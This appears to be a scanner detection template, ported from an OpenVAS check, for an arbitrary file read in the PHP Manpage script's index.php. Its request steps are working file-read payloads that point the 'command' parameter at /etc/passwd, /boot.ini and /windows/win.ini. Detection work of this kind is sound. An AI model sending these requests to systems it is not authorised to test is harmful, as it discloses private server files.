@@ -1,0 +1,124 @@
+# PHP Manpage — arbitrary file read through the command parameter of index.php
+#
+# index.php of the PHP Manpage script passes the command parameter to the file system without restricting it,
+# so an absolute path discloses any file the web server can read.
+#
+# Detection (QoD 75, read-only): under the web root and /php, GET /manpage/index.php?command=/etc/passwd,
+# /boot.ini and /windows/win.ini; the reply must hold the content of one of them (root:...:0:0:, "[boot loader]"
+# or "for 16-bit app support"), as the source checks. A control request for a random non-existent file must not
+# show any of them, so a server that returns the same page for any command is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/manpage_file_disclosure.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file rules out catch-all servers.
+uid: 0d80fc26-a3bd-4329-8e1b-6f156b84a9cd
+name: "PHP Manpage index.php command arbitrary file read"
+description: |
+  The index.php script of the PHP Manpage application reads the file named by its command parameter without
+  restricting the path, which discloses files readable by the web server.
+
+  This check requests /manpage/index.php with a command that names /etc/passwd, /boot.ini or /windows/win.ini
+  and reports the issue when the reply holds the content of one of them, while a request for a random
+  non-existent file does not. Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [manpage, file-read, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL pre2008/manpage_file_disclosure.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "/etc/noctis" + rand_hex(6) }
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/php"]
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {status: 0, body: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: read-passwd
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/manpage/index.php?command=/etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-boot
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/manpage/index.php?command=/boot.ini"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: boot
+
+  - id: read-win
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/manpage/index.php?command=/windows/win.ini"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: win
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/manpage/index.php?command={{sc.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if type_of(r.body) == "string" { r.body } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(pw)) || hit.call(txt.call(boot)) || hit.call(txt.call(win));
+      #{ ok: any && ctl.status > 0 && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "PHP Manpage index.php command arbitrary file read"
+        description: "A request to /manpage/index.php with the command parameter set to a system file path returned the content of the file, while a request for a random non-existent file did not: any file readable by the web server can be disclosed."
+        remediation: "Remove the PHP Manpage script or restrict the command parameter to the manual pages directory, and do not expose it to untrusted users."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/manpage/index.php?command=/etc/passwd (or /boot.ini, /windows/win.ini) returned system file content; a random non-existent file did not"
+      stop: true
